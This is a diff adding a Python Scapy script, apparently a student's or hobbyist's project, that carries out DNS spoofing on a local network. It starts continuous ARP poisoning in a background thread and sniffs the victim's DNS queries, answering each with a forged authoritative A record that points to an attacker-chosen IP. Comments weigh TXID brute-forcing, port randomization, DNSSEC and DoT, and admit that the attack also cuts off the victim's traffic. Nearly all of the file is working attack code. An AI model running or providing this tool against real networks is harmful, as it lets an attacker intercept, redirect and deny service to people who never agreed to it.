@@ -1,0 +1,85 @@
+from scapy.all import *
+
+import threading
+
+import arp_poisoning
+
+# At first glance I am a bit lot with how i should do this. A few problems:
+# Q1: How often does the victim use normal DNS - no DoT and no DNSSEC, and what do do?
+# A1: It depends on how own the DNS implementaion is: a) if no sport randomization then
+# it is kind of reasonable to brute force the 16 bit TXID. To make things faster
+# i shouldnt sample one TXID at a time but i should generate all of them at once
+# to save time when generating the fake responses since I am in a race with the real
+# response. b) If there is port randomization then brute formcing 32 bits is kind of
+# impossible with the small timeframe that i have to send the forged request.
+#
+# Note, DNSSEC eliminates the possibility for forged response. This tool will
+# not consider cases where DNSSEC is enabled.
+# Note, DoT stops me from doing MitM attack first such as ARP poisoning to get the
+# sport and the TXID. If no DoT then the DNS spoofing is trivial I just need to do
+# ARP poisoning and redirect the traffic to the DNS server from the victim to me and
+# become something like a proxy. To keep things simple I will do the DNS spoofing
+# without redirecting the other trafic back to the DNS server and vice versa. In this
+# way I will also be attacking the availability depite it not being intentional.
+# If on the same network it is reasonable to assume thet the DHCP gave us the same
+# DNS server IP so i can use the one that I have.
+#
+# It is assumed that the attacker is off-path
+#
+# In the worst case i have to know the sport and TXID of the victim's request.
+# For now assume no DoT
+#
+# To become in-path i will use the ARP poisoning to make myself the DNS server
+
+
+def dns_callback(packet, ip_to_redirect_to, victim_IP):
+    if packet.haslayer(DNS) and packet[DNS].qr == 0 and packet[IP].src == victim_IP:
+        query = packet[DNS]
+
+        response = (
+            IP(src=packet[IP].dst, dst=packet[IP].src)
+            / UDP(sport=53, dport=packet[UDP].sport)
+            / DNS(
+                id=query.id,
+                qr=1,
+                aa=1,
+                rd=query.rd,
+                qd=query.qd,
+                an=DNSRR(
+                    rrname=query.qd.qname, type="A", ttl=300, rdata=ip_to_redirect_to
+                ),
+            )
+        )
+
+        send(response, verbose=False)
+        print("DNS response sent!")
+
+# This works only if no DoT and no DNSSEC.
+# Also i should be careful with the input for who i pretend to be in the arp poisoning
+# since the DNS Server who i pretend to be may or may not be inLAN.
+# inLAN: I have to pretend to be the DNS server
+# outLAN: I have to pretend to be the gateway and then i have to redirect the outgoing
+# traffic which i want to permit. If i dont formard the things the victim will never be
+# able to access the poisoned ip. SO i have to forward some of the trafic to the actual
+# gateway.
+def dns_spoofing(dns_conf):
+    # Poison continuously in the background.
+    # Force indefinite rounds so the victim's ARP cache stays poisoned for the whole capture.
+    arp_conf = dict(dns_conf["arp_conf"])
+    arp_conf["num_rounds"] = -1
+
+    poisoner = threading.Thread(
+        target=arp_poisoning.arp_attack,
+        args=(arp_conf,),
+        # die automatically when the main thread exits
+        daemon=True,  
+    )
+    poisoner.start()
+
+    sniff(
+        filter="udp port 53",
+        prn=lambda packet: dns_callback(
+            packet, dns_conf["ip_to_redirect_to"], dns_conf["victim_IP"]
+        ),
+        store=0,
+    )
